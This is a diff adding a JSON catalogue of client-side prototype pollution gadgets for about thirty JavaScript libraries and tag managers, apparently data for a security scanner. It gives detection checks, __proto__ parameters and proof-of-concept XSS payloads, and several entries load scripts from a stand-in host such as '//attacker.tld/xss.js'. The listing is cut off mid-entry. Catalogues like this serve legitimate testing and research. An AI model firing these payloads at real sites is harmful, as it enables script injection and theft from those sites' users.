@@ -1,0 +1,1070 @@
+[
+  {
+    "id": "jquery",
+    "library": "jQuery",
+    "npm_package": "jquery",
+    "detection_js": "typeof window.jQuery !== 'undefined' || typeof window.$ !== 'undefined'",
+    "version_check": "window.jQuery && window.jQuery.fn && window.jQuery.fn.jquery",
+    "impact": "XSS",
+    "gadgets": [
+      {
+        "name": "html_context",
+        "description": "jQuery(html, context) \u2014 context key pollution executes as eval",
+        "payload_param": "__proto__[context]",
+        "payload_value": "<img/src/onerror=alert(1)>",
+        "trigger": "$(html) call",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "url_array_script",
+        "description": "$.get/$.ajax with polluted url array triggers script load",
+        "payload_param": "__proto__[url][]",
+        "payload_value": "data:,alert(1)//",
+        "trigger": "$.ajax() or $.get() calls",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "dataType_script",
+        "description": "$.ajax dataType=script combined with polluted url",
+        "payload_param": "__proto__[dataType]",
+        "payload_value": "script",
+        "trigger": "$.ajax() calls",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "src_attr",
+        "description": "$(x).attr('src', val) with polluted src",
+        "payload_param": "__proto__[src]",
+        "payload_value": "data:,alert(1)//",
+        "trigger": ".attr('src') reads",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "vue",
+    "library": "Vue.js",
+    "npm_package": "vue",
+    "detection_js": "typeof window.Vue !== 'undefined'",
+    "version_check": "window.Vue && window.Vue.version",
+    "impact": "XSS",
+    "gadgets": [
+      {
+        "name": "v_if_code_exec",
+        "description": "Vue v-if attribute pollution \u2014 executes arbitrary JS in template compiler",
+        "payload_param": "__proto__[v-if]",
+        "payload_value": "_c.constructor('alert(1)')()",
+        "trigger": "Vue component mounting",
+        "versions": "2.x",
+        "confidence": "speculative"
+      },
+      {
+        "name": "template_innerHTML",
+        "description": "Vue template innerHTML pollution",
+        "payload_param": "__proto__[template][innerHTML]",
+        "payload_value": "<script>alert(1)<\\/script>",
+        "trigger": "Vue.$mount()",
+        "versions": "2.x",
+        "confidence": "speculative"
+      },
+      {
+        "name": "attrs_pollution",
+        "description": "Vue attrs object pollution \u2192 event handler injection",
+        "payload_param": "__proto__[attrs][onmouseover]",
+        "payload_value": "alert(1)",
+        "trigger": "Vue render functions",
+        "versions": "2.x, 3.x",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "mounted_hook",
+        "description": "Vue lifecycle hook pollution",
+        "payload_param": "__proto__[mounted]",
+        "payload_value": "alert(1)",
+        "trigger": "Component mount lifecycle",
+        "versions": "2.x",
+        "confidence": "speculative"
+      },
+      {
+        "name": "render_function",
+        "description": "Vue render function pollution",
+        "payload_param": "__proto__[render]",
+        "payload_value": "_c.constructor('alert(1)')()",
+        "trigger": "Vue component rendering",
+        "versions": "2.x",
+        "confidence": "speculative"
+      },
+      {
+        "name": "data_keys",
+        "description": "Vue data keys pollution via Object.keys enumeration",
+        "payload_param": "__proto__[pptest]",
+        "payload_value": "alert(1)",
+        "trigger": "data() function enumeration",
+        "versions": "2.x",
+        "confidence": "heuristic"
+      }
+    ],
+    "confidence": "heuristic",
+    "reference": "https://portswigger.net/web-security/prototype-pollution/client-side",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "lodash",
+    "library": "Lodash",
+    "npm_package": "lodash",
+    "detection_js": "typeof window._ !== 'undefined' && typeof window._.VERSION !== 'undefined'",
+    "version_check": "window._ && window._.VERSION",
+    "impact": "XSS via template injection",
+    "gadgets": [
+      {
+        "name": "sourceURL_template",
+        "description": "Lodash template sourceURL pollution with unicode line terminators triggers JS execution",
+        "payload_param": "__proto__[sourceURL]",
+        "payload_value": "\u2028\u2029alert(1)",
+        "trigger": "_.template() compilation",
+        "versions": "<= 4.17.15",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "template_variable",
+        "description": "Lodash template variable option pollution",
+        "payload_param": "__proto__[variable]",
+        "payload_value": "a);alert(1);//",
+        "trigger": "_.template() with variable option",
+        "versions": "<= 4.17.20",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "sanitize-html",
+    "library": "sanitize-html",
+    "npm_package": "sanitize-html",
+    "detection_js": "typeof window.sanitizeHtml !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via sanitizer bypass",
+    "gadgets": [
+      {
+        "name": "allowedTags_wildcard",
+        "description": "Pollute allowed attributes list to bypass sanitization",
+        "payload_param": "__proto__[*][]",
+        "payload_value": "onload",
+        "trigger": "sanitizeHtml() call",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "innerText_bypass",
+        "description": "Pollute innerText to inject raw HTML",
+        "payload_param": "__proto__[innerText]",
+        "payload_value": "<script>alert(1)<\\/script>",
+        "trigger": "sanitizeHtml() output insertion",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "dompurify",
+    "library": "DOMPurify",
+    "npm_package": "dompurify",
+    "detection_js": "typeof window.DOMPurify !== 'undefined'",
+    "version_check": "window.DOMPurify && window.DOMPurify.version",
+    "impact": "XSS via sanitizer bypass",
+    "gadgets": [
+      {
+        "name": "ALLOWED_ATTR",
+        "description": "Pollute DOMPurify ALLOWED_ATTR config to allow onerror",
+        "payload_param": "__proto__[ALLOWED_ATTR][0]",
+        "payload_value": "onerror",
+        "trigger": "DOMPurify.sanitize() call",
+        "versions": "<= 2.0.12",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "documentMode_ie",
+        "description": "Pollute documentMode to trigger legacy IE code path",
+        "payload_param": "__proto__[documentMode]",
+        "payload_value": "9",
+        "trigger": "DOMPurify.sanitize() with IE compat code",
+        "versions": "<= 2.2.2",
+        "confidence": "speculative"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "js-xss",
+    "library": "js-xss",
+    "npm_package": "xss",
+    "detection_js": "typeof window.filterXSS !== 'undefined' || typeof window.xss !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via sanitizer bypass",
+    "gadgets": [
+      {
+        "name": "whiteList_img",
+        "description": "Pollute whiteList to allow onerror on img tags",
+        "payload_param": "__proto__[whiteList][img][0]",
+        "payload_value": "onerror",
+        "trigger": "filterXSS() call",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "google-closure",
+    "library": "Google Closure Library",
+    "npm_package": "google-closure-library",
+    "detection_js": "typeof window.goog !== 'undefined'",
+    "version_check": "window.goog && window.goog.CLOSURE_DEFINES",
+    "impact": "XSS, script injection",
+    "gadgets": [
+      {
+        "name": "onerror_wildcard",
+        "description": "Closure wildcard attribute pollution \u2014 allows any event handler",
+        "payload_param": "__proto__[* ONERROR]",
+        "payload_value": "1",
+        "trigger": "goog.dom element creation",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "CLOSURE_BASE_PATH",
+        "description": "Hijack Closure base path to load arbitrary scripts",
+        "payload_param": "__proto__[CLOSURE_BASE_PATH]",
+        "payload_value": "data:,alert(1)//",
+        "trigger": "goog.require() / dynamic module loading",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "marionette-backbone",
+    "library": "Marionette.js / Backbone.js",
+    "npm_package": "backbone.marionette",
+    "detection_js": "typeof window.Backbone !== 'undefined' || typeof window.Marionette !== 'undefined'",
+    "version_check": "window.Backbone && window.Backbone.VERSION",
+    "impact": "XSS",
+    "gadgets": [
+      {
+        "name": "tagName_img",
+        "description": "Pollute tagName to force img creation, then onerror fires",
+        "payload_param": "__proto__[tagName]",
+        "payload_value": "img",
+        "trigger": "Backbone View rendering with createElement",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "onerror_handler",
+        "description": "Pollute onerror array on view element",
+        "payload_param": "__proto__[onerror][]",
+        "payload_value": "alert(1)",
+        "trigger": "Backbone View event delegation",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "knockout",
+    "library": "Knockout.js",
+    "npm_package": "knockout",
+    "detection_js": "typeof window.ko !== 'undefined'",
+    "version_check": "window.ko && window.ko.version",
+    "impact": "XSS via observable pollution",
+    "gadgets": [
+      {
+        "name": "array_prototype_pollution",
+        "description": "Pollute Array.prototype[4] to inject code in Knockout binding",
+        "payload_param": "__proto__[4]",
+        "payload_value": "a':1,[alert(1)]:1,'b",
+        "trigger": "ko.applyBindings() data-bind evaluation",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "zepto",
+    "library": "Zepto.js",
+    "npm_package": "zepto",
+    "detection_js": "typeof window.Zepto !== 'undefined' || (typeof window.$ !== 'undefined' && typeof window.$.zepto !== 'undefined')",
+    "version_check": "window.Zepto && window.Zepto.zepto && window.Zepto.zepto.version",
+    "impact": "XSS",
+    "gadgets": [
+      {
+        "name": "onerror_event",
+        "description": "Pollute onerror via Zepto event binding",
+        "payload_param": "__proto__[onerror]",
+        "payload_value": "alert(1)",
+        "trigger": "Zepto DOM event binding",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "html_injection",
+        "description": "Pollute html property for innerHTML injection",
+        "payload_param": "__proto__[html]",
+        "payload_value": "<img/src/onerror=alert(1)>",
+        "trigger": "$.html() or $(el).html() calls",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "segment-analytics",
+    "library": "Segment Analytics.js",
+    "npm_package": "analytics.js",
+    "detection_js": "typeof window.analytics !== 'undefined' && typeof window.analytics.track !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS",
+    "gadgets": [
+      {
+        "name": "script_array_inject",
+        "description": "Pollute script array to inject HTML payload via Segment integration",
+        "payload_param": "__proto__[script][1]",
+        "payload_value": "<img/src/onerror=alert(1)>",
+        "trigger": "Segment script loading in integration init",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "google-tag-manager",
+    "library": "Google Tag Manager",
+    "npm_package": null,
+    "detection_js": "typeof window.google_tag_manager !== 'undefined' || typeof window.dataLayer !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS, script injection",
+    "gadgets": [
+      {
+        "name": "srcdoc_inject",
+        "description": "Pollute srcdoc to inject HTML into GTM iframe",
+        "payload_param": "__proto__[srcdoc][]",
+        "payload_value": "<script>alert(1)<\\/script>",
+        "trigger": "GTM iframe creation",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "require_codeexec",
+        "description": "GTM internal require() call with polluted queue",
+        "payload_param": "__proto__[q][0][0]",
+        "payload_value": "require",
+        "trigger": "GTM initialization",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "google-analytics",
+    "library": "Google Analytics (gtag.js / ga.js)",
+    "npm_package": null,
+    "detection_js": "typeof window.ga !== 'undefined' || typeof window.gtag !== 'undefined'",
+    "version_check": null,
+    "impact": "Cookie injection, code execution",
+    "gadgets": [
+      {
+        "name": "cookieName_inject",
+        "description": "Pollute cookieName to inject arbitrary cookies",
+        "payload_param": "__proto__[cookieName]",
+        "payload_value": "COOKIE=Injection;",
+        "trigger": "GA cookie initialization",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "require_codeexec",
+        "description": "GA require() polluted call chain",
+        "payload_param": "__proto__[q][0][0]",
+        "payload_value": "require",
+        "trigger": "GA plugin loading",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "tealium-utag",
+    "library": "Tealium Universal Tag (utag.js)",
+    "npm_package": null,
+    "detection_js": "typeof window.utag !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via iframe src injection",
+    "gadgets": [
+      {
+        "name": "src_iframe_inject",
+        "description": "Pollute src property to inject into Tealium's dynamic iframe",
+        "payload_param": "__proto__[src]",
+        "payload_value": "data:,alert(1)//",
+        "trigger": "utag.js iframe creation",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "adobe-dtm",
+    "library": "Adobe Dynamic Tag Manager",
+    "npm_package": null,
+    "detection_js": "typeof window._satellite !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via script src injection",
+    "gadgets": [
+      {
+        "name": "src_script_inject",
+        "description": "Pollute src to load arbitrary script via Adobe DTM",
+        "payload_param": "__proto__[src]",
+        "payload_value": "data:,alert(1)//",
+        "trigger": "Adobe DTM script tag creation",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "akamai-boomerang",
+    "library": "Akamai Boomerang (mPulse)",
+    "npm_package": null,
+    "detection_js": "typeof window.BOOMR !== 'undefined'",
+    "version_check": "window.BOOMR && window.BOOMR.version",
+    "impact": "XSS, script loading",
+    "gadgets": [
+      {
+        "name": "BOOMR_flag",
+        "description": "Pollute BOOMR flag to trigger alternate code path for script loading",
+        "payload_param": "__proto__[BOOMR]",
+        "payload_value": "1",
+        "trigger": "Boomerang init sequence",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "url_external_script",
+        "description": "Pollute url to load external script via Boomerang beacon",
+        "payload_param": "__proto__[url]",
+        "payload_value": "//attacker.tld/xss.js",
+        "trigger": "Boomerang dynamic script loading",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "recaptcha",
+    "library": "Google reCAPTCHA",
+    "npm_package": null,
+    "detection_js": "typeof window.grecaptcha !== 'undefined' || document.querySelector('script[src*=\"recaptcha\"]') !== null",
+    "version_check": null,
+    "impact": "XSS via iframe srcdoc injection",
+    "gadgets": [
+      {
+        "name": "srcdoc_iframe",
+        "description": "Pollute srcdoc array on reCAPTCHA iframe creation",
+        "payload_param": "__proto__[srcdoc][]",
+        "payload_value": "<script>alert(1)<\\/script>",
+        "trigger": "reCAPTCHA widget initialization",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "hcaptcha",
+    "library": "hCaptcha",
+    "npm_package": null,
+    "detection_js": "typeof window.hcaptcha !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via assethost pollution",
+    "gadgets": [
+      {
+        "name": "assethost_js",
+        "description": "Pollute assethost to load JS from attacker domain",
+        "payload_param": "__proto__[assethost]",
+        "payload_value": "javascript:alert(1)//",
+        "trigger": "hCaptcha widget asset loading",
+        "versions": "fixed in newer versions",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "wistia",
+    "library": "Wistia Embedded Video",
+    "npm_package": null,
+    "detection_js": "typeof window.Wistia !== 'undefined' || typeof window._wq !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via innerHTML pollution",
+    "gadgets": [
+      {
+        "name": "innerHTML_inject",
+        "description": "Pollute innerHTML to inject HTML via Wistia player init",
+        "payload_param": "__proto__[innerHTML]",
+        "payload_value": "<img/src/onerror=alert(1)>",
+        "trigger": "Wistia player DOM setup",
+        "versions": "fixed",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "embedly",
+    "library": "Embedly Cards",
+    "npm_package": null,
+    "detection_js": "document.querySelector('script[src*=\"cdn.embedly\"]') !== null",
+    "version_check": null,
+    "impact": "XSS via onload pollution",
+    "gadgets": [
+      {
+        "name": "onload_handler",
+        "description": "Pollute onload handler on Embedly card script element",
+        "payload_param": "__proto__[onload]",
+        "payload_value": "alert(1)",
+        "trigger": "Embedly card script tag creation",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "popper",
+    "library": "Popper.js",
+    "npm_package": "@popperjs/core",
+    "detection_js": "typeof window.Popper !== 'undefined'",
+    "version_check": "window.Popper && window.Popper.VERSION",
+    "impact": "XSS via CSS transition events",
+    "gadgets": [
+      {
+        "name": "arrow_style",
+        "description": "Pollute arrow.style to inject CSS that triggers transition events",
+        "payload_param": "__proto__[arrow][style]",
+        "payload_value": "color:red",
+        "trigger": "Popper tooltip creation with arrow",
+        "versions": "1.x",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "ontransitionend",
+        "description": "Inject ontransitionend handler via arrow element pollution",
+        "payload_param": "__proto__[arrow][ontransitionend]",
+        "payload_value": "alert(1)",
+        "trigger": "CSS transition on Popper arrow element",
+        "versions": "1.x",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "i18next",
+    "library": "i18next",
+    "npm_package": "i18next",
+    "detection_js": "typeof window.i18next !== 'undefined'",
+    "version_check": "window.i18next && window.i18next.options",
+    "impact": "XSS via namespace separator injection",
+    "gadgets": [
+      {
+        "name": "nsSeparator_xss",
+        "description": "Pollute nsSeparator to inject XSS payload in translation key parsing",
+        "payload_param": "__proto__[nsSeparator]",
+        "payload_value": "<img/src/onerror=alert(1)>",
+        "trigger": "i18next.t() translation lookup",
+        "versions": "all",
+        "confidence": "confirmed"
+      },
+      {
+        "name": "lng_cimode",
+        "description": "Force cimode language to expose key paths",
+        "payload_param": "__proto__[lng]",
+        "payload_value": "cimode",
+        "trigger": "i18next language initialization",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "demandbase",
+    "library": "Demandbase Tag",
+    "npm_package": null,
+    "detection_js": "typeof window.Demandbase !== 'undefined' || document.querySelector('script[src*=\"demandbase\"]') !== null",
+    "version_check": null,
+    "impact": "XSS via nested config pollution",
+    "gadgets": [
+      {
+        "name": "recommendation_api_url",
+        "description": "Pollute nested Config.SiteOptimization.recommendationApiURL to SSRF/XSS",
+        "payload_param": "__proto__[Config][SiteOptimization][recommendationApiURL]",
+        "payload_value": "//attacker.tld/",
+        "trigger": "Demandbase recommendation API call",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "analytics-google-tag-manager",
+    "library": "@analytics/google-tag-manager",
+    "npm_package": "@analytics/google-tag-manager",
+    "detection_js": "typeof window.dataLayer !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via external script loading",
+    "gadgets": [
+      {
+        "name": "customScriptSrc",
+        "description": "Pollute customScriptSrc to load arbitrary external script",
+        "payload_param": "__proto__[customScriptSrc]",
+        "payload_value": "//attacker.tld/xss.js",
+        "trigger": "GTM analytics plugin initialization",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "pendo-agent",
+    "library": "Pendo Agent",
+    "npm_package": null,
+    "detection_js": "typeof window.pendo !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via data host hijacking",
+    "gadgets": [
+      {
+        "name": "dataHost_hijack",
+        "description": "Pollute dataHost to load Pendo resources from attacker server",
+        "payload_param": "__proto__[dataHost]",
+        "payload_value": "attacker.tld/xss.js#",
+        "trigger": "Pendo agent initialization",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "twitter-uwt",
+    "library": "Twitter UWT (Universal Website Tag)",
+    "npm_package": null,
+    "detection_js": "typeof window.twq !== 'undefined' || document.querySelector('script[src*=\"static.ads-twitter\"]') !== null",
+    "version_check": null,
+    "impact": "XSS via hif (href if) array pollution",
+    "gadgets": [
+      {
+        "name": "hif_javascript",
+        "description": "Pollute hif array with javascript: URI for XSS",
+        "payload_param": "__proto__[hif][]",
+        "payload_value": "javascript:alert(1)",
+        "trigger": "Twitter UWT link click handler",
+        "versions": "fixed",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "scriptaculous",
+    "library": "script.aculo.us",
+    "npm_package": "scriptaculous",
+    "detection_js": "typeof window.Scriptaculous !== 'undefined' || typeof window.Effect !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via style element injection",
+    "gadgets": [
+      {
+        "name": "parseStyleElement_innerHTML",
+        "description": "Pollute __parseStyleElement.innerHTML via constructor chain",
+        "payload_param": "__proto__[__parseStyleElement][innerHTML]",
+        "payload_value": "<img/src/onerror=alert(1)>",
+        "trigger": "script.aculo.us Builder.node() calls",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "sprint",
+    "library": "Sprint.js",
+    "npm_package": "sprint.js",
+    "detection_js": "typeof window.$ !== 'undefined' && typeof window.$.sprint !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via template interpolation",
+    "gadgets": [
+      {
+        "name": "div_intro_template",
+        "description": "Pollute Sprint template intro div to inject XSS payload",
+        "payload_param": "__proto__[div][intro]",
+        "payload_value": "<img src onerror=alert(1)>",
+        "trigger": "Sprint.js DOM element creation",
+        "versions": "all",
+        "confidence": "confirmed"
+      }
+    ],
+    "confidence": "confirmed",
+    "reference": "https://github.com/BlackFan/client-side-prototype-pollution/tree/77e2545ebfb6a820d0d17ddfefae70f0a18a7665/gadgets",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "google-analytics-advanced",
+    "library": "Google Analytics (hitCallback gadget)",
+    "npm_package": null,
+    "detection_js": "typeof window.ga !== 'undefined' || typeof window.gtag !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via setTimeout/hitCallback chain",
+    "gadgets": [
+      {
+        "name": "hitCallback_setTimeout",
+        "description": "Pollute hitCallback \u2014 GA passes it directly to setTimeout() without sanitisation",
+        "payload_param": "__proto__[hitCallback]",
+        "payload_value": "alert(1)",
+        "trigger": "ga('send', ...) hit completion callback",
+        "versions": "all",
+        "sink": "setTimeout",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "transport_url",
+        "description": "Pollute transport beacon URL to exfiltrate data or trigger SSRF",
+        "payload_param": "__proto__[transport]",
+        "payload_value": "beacon",
+        "trigger": "GA beacon transport configuration",
+        "versions": "all",
+        "sink": "navigator.sendBeacon",
+        "confidence": "heuristic"
+      }
+    ],
+    "confidence": "heuristic",
+    "reference": "https://portswigger.net/web-security/prototype-pollution/client-side",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "google-tag-manager-advanced",
+    "library": "Google Tag Manager (sequence/event_callback gadgets)",
+    "npm_package": null,
+    "detection_js": "typeof window.google_tag_manager !== 'undefined' || typeof window.dataLayer !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via eval/setTimeout chains",
+    "gadgets": [
+      {
+        "name": "sequence_eval",
+        "description": "GTM sequence property passed to eval() for tag ordering \u2014 direct code execution",
+        "payload_param": "__proto__[sequence]",
+        "payload_value": "alert(1)",
+        "trigger": "GTM tag sequencing logic",
+        "versions": "all",
+        "sink": "eval",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "event_callback_setTimeout",
+        "description": "GTM event_callback passed to setTimeout() after event fires",
+        "payload_param": "__proto__[event_callback]",
+        "payload_value": "alert(1)",
+        "trigger": "GTM dataLayer.push({event:...}) callback",
+        "versions": "all",
+        "sink": "setTimeout",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "jsm_eval",
+        "description": "GTM JavaScript macro (jsm) template executed via Function()",
+        "payload_param": "__proto__[jsm]",
+        "payload_value": "alert(1)",
+        "trigger": "GTM JavaScript macro evaluation",
+        "versions": "all",
+        "sink": "Function",
+        "confidence": "heuristic"
+      }
+    ],
+    "confidence": "heuristic",
+    "reference": "https://portswigger.net/web-security/prototype-pollution/client-side",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "adobe-dtm-advanced",
+    "library": "Adobe DTM / Adobe Launch (advanced gadgets)",
+    "npm_package": null,
+    "detection_js": "typeof window._satellite !== 'undefined'",
+    "version_check": null,
+    "impact": "XSS via innerHTML / script.src / SSRF",
+    "gadgets": [
+      {
+        "name": "cspNonce_innerHTML",
+        "description": "Pollute cspNonce \u2014 Adobe DTM injects it into innerHTML of a style tag",
+        "payload_param": "__proto__[cspNonce]",
+        "payload_value": "<img/src/onerror=alert(1)>",
+        "trigger": "Adobe DTM CSP nonce injection during init",
+        "versions": "all",
+        "sink": "innerHTML",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "bodyHiddenStyle_innerHTML",
+        "description": "Pollute bodyHiddenStyle \u2014 inserted as innerHTML into a style element",
+        "payload_param": "__proto__[bodyHiddenStyle]",
+        "payload_value": "</style><script>alert(1)</script>",
+        "trigger": "Adobe DTM body style injection",
+        "versions": "all",
+        "sink": "innerHTML",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "trackingServerSecure_scriptSrc",
+        "description": "Pollute trackingServerSecure to load arbitrary script via script.src",
+        "payload_param": "__proto__[trackingServerSecure]",
+        "payload_value": "//attacker.tld/xss.js",
+        "trigger": "Adobe DTM secure tracking server script load",
+        "versions": "all",
+        "sink": "script.src",
